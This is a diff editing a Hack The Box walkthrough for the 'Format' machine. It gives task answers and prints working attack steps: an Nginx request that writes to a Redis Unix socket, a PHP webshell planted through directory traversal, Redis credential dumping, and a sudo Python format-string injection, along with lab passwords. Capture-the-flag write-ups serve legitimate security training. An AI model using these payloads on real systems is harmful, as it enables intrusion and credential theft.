@@ -1,26 +1,26 @@
-# FORMAT
+# Format
 
-[Machine link](https://app.hackthebox.com/machines/Soccer)
+[Machine link](https://app.hackthebox.com/machines/Format)
 
 ![Machine Badge](https://img.shields.io/badge/Machine-Format-yellow)
 ![OS](https://img.shields.io/badge/OS-Linux-orange)
 ![Difficulty](https://img.shields.io/badge/Difficulty-Easy-yellow)
 
-| Property         | Value                             |
-| ---------------- | --------------------------------- |
-| **OS**           | Linux                             |
-| **Difficulty**   | Easy                              |
-| **Release Date** | 2023-05-12                        |
-| **Retire Date**  | 2023-09-30                        |
-| **IP**           | `10.129.229.3`                    |
-| **Techniques**   | Directory Traversal, RCE          |
-| **Tags**         | `#web` `#RCE` `#privesc` `#linux` |
+| Property         | Value                                                                                                                           |
+| ---------------- | ------------------------------------------------------------------------------------------------------------------------------- |
+| **OS**           | Linux                                                                                                                           |
+| **Difficulty**   | Easy                                                                                                                            |
+| **Release Date** | 2023-05-12                                                                                                                      |
+| **Retire Date**  | 2023-09-30                                                                                                                      |
+| **IP**           | `10.129.229.3`                                                                                                                  |
+| **Techniques**   | Gitea source review, Nginx→Redis Unix socket SSRF, PHP directory traversal RCE, Redis credential dump, Python `str.format()` injection (`sudo /usr/bin/license`) |
+| **Tags**         | `#web` `#redis` `#lfi` `#rce` `#privesc` `#linux`                                                                               |
 
 ---
 
 ## Summary
 
-Format is a medium-difficulty Linux machine that highlights security problems caused by how a solution is structured. The foothold involves PHP source code review, uncovering and exploiting a local file read/write vulnerability and capitalising on a misconfiguration in Nginx to execute commands on a Redis Unix socket. Lateral movement includes exploring the Redis database to uncover user passwords, while privilege escalation revolves around a Python script running with root privileges, which is susceptible to code injection.
+**Format** is a Linux machine that highlights security issues caused by how an application is wired together. The foothold involves reviewing PHP source code on Gitea, uncovering a local file read/write (directory traversal) vulnerability, and abusing an Nginx reverse-proxy misconfiguration to send commands directly to a Redis Unix socket and upgrade an account to `pro`—unlocking file uploads and RCE as `www-data`. Lateral movement queries the Redis database to recover `cooper`'s SSH password, and privilege escalation exploits a Python `str.format()` injection vulnerability in `/usr/bin/license` (runnable via `sudo`) to leak the root secret.
 
 ---
 
@@ -62,7 +62,7 @@ OS and Service detection performed. Please report any incorrect results at https
 Nmap done: 1 IP address (1 host up) scanned in 44.53 seconds
 ```
 
-On entering the IP into my browser, it returns the subdomain `http://app.microblog.htb`
+On entering the IP into my browser, it redirects to `http://app.microblog.htb`:
 
 ```console
 ❯ echo "10.129.229.3 app.microblog.htb" | sudo tee -a /etc/hosts
@@ -71,52 +71,51 @@ On entering the IP into my browser, it returns the subdomain `http://app.microbl
 10.129.229.3 microblog.htb
 ```
 
-## Task 1
+### Task 1
 
 **How many open TCP ports are listening on Format?**
 
 **ans:** `3`
 
-## Task 2
+### Task 2
 
 **The website on port 80 is a micro-blogging website. Users are allowed to create subdomains of what domain?**
 
 **ans:** `microblog.htb`
 
-## Task 3
+### Task 3
 
 **What application is hosted on TCP 3000?**
 
 **ans:** `gitea`
 
-## Task 4
+### Task 4
 
 **What is the name of the file that each microblog gets that contains a list of all of the files holding the content of the microblog?**
 
 **ans:** `order.txt`
 
-## Task 5
+### Task 5
 
-**What is the relative path of the page in a microblog that containers a directory traversal?**
+**What is the relative path of the page in a microblog that contains a directory traversal?**
 
-In the `POST /edit/index.php` request, when you replace the value of `id` with a `/etc/passwd` it prints out the contents of `passwd`
+In the `POST /edit/index.php` request, replacing the value of `id` with `/etc/passwd` prints out the contents of `passwd`.
 
 **ans:** `/edit/index.php`
 
-## Task 6
+### Task 6
 
 **What kind of database is queried by the site to see if the user is pro or not?**
 
-Study `microblog/microblog-template/index.php` on Gitea
+Studying `microblog/microblog-template/index.php` on Gitea reveals the database type.
 
 **ans:** `redis`
 
-## Task 7
+### Task 7
 
-**Once your account is pro, what is the third option available along side h1 and txt?**
+**Once your account is pro, what is the third option available alongside h1 and txt?**
 
-Create a post on your microblog. Intercept the request on Burp Suite and send to repeater
-To make our account pro we exploit the redis proxy by sending
+Create a post on your microblog, intercept the request in Burp Suite, and send it to Repeater. To make our account `pro`, we exploit the Nginx→Redis proxy by sending:
 
 ```http
 HSET /static/unix:%2Fvar%2Frun%2Fredis%2Fredis%2Esock:admin%20pro%20%22true%22%20aa/styles.css HTTP/1.1
@@ -135,29 +134,29 @@ In addition to `h2` and `txt`, we now have `img`.
 
 **ans:** `img`
 
-## Task 8
+### Task 8
 
 **What is the relative path to the writable folder only available to pro users?**
 
-When I upload and image and view it the URL has in its path `uploads`
+When I upload an image and view it, the URL path contains `uploads`.
 
 **ans:** `/uploads`
 
-## Task 9
+### Task 9
 
 **What user is the webserver running as?**
 
-Now we exploit the directory traversal to obtain a reverse shell
+Now we exploit the directory traversal to obtain a reverse shell.
 
-Firstly we create our own post
+First, we create our own post:
 
 ```console
 id=../uploads/admin.php&txt=<?php+echo+"admin";+?>
 ```
 
-When we visit the URL `http://admin.microblog.htb/uploads/admin.php` it prints admin
+When we visit `http://admin.microblog.htb/uploads/admin.php`, it prints `admin`.
 
-Now we create php script
+Now we write a PHP webshell:
 
 ```console
 id=../uploads/admin.php&txt=<?php+system($_REQUEST['cmd']);+?>
@@ -200,11 +199,11 @@ cat: user.txt: Permission denied
 
 **ans:** `www-data`
 
-## Task 10
+### Task 10
 
 **What is the cooper user's password?**
 
-Now `www-data` has access to `cooper` home directory but lacks read permissions, so we check the redis database for password
+`www-data` can list `/home/cooper` but lacks read permissions on `user.txt`, so we check the Redis database for passwords:
 
 ```console
 redis-cli -s /var/run/redis/redis.sock
@@ -242,21 +241,21 @@ false
 
 **ans:** `zooperdoopercooper`
 
-## User Flag
+### Task 11: User Flag
 
 **Submit the flag located in the cooper user's home directory.**
 
-Now that we have cooper's credentials we ssh into the server using his account
+Now that we have `cooper`'s credentials, we SSH into the server:
 
 ```console
 ssh cooper@10.129.229.3
 cooper@format:~$ ls
 user.txt
 cooper@format:~$ cat user.txt
-84ebbdede69e4b048ce4cbdc762325b2
+84eb…25b2
 ```
 
-## Task 12
+### Task 12
 
 **What is the full path to the binary that cooper can run with root privileges using sudo?**
 
@@ -273,7 +272,7 @@ User cooper may run the following commands on format:
 
 **ans:** `/usr/bin/license`
 
-## Task 13
+### Task 13
 
 **What is the hidden secret used by the application?**
 
@@ -413,9 +412,9 @@ gAAAAABrKVIwDYo_5yh1XwRdSy9ClMRSVIyuTkFe-xm9zD4rnHIP_DuyxKImHnEF-52VdhGaXr04rVMA
 
 **ans:** `unCR4ckaBL3Pa$$w0rd`
 
-## Root Flag
+### Root Flag
 
-We su to root with our newly found secret which also serves as the password
+We `su` to `root` using the leaked secret, which also serves as the root password:
 
 ```console
 cooper@format:~$ su -
@@ -423,5 +422,5 @@ Password:
 root@format:~# ls
 license  reset	root.txt
 root@format:~# cat root.txt
-582b767ff2c2ea647509cea84b60d8f2
+582b…d8f2
 ```
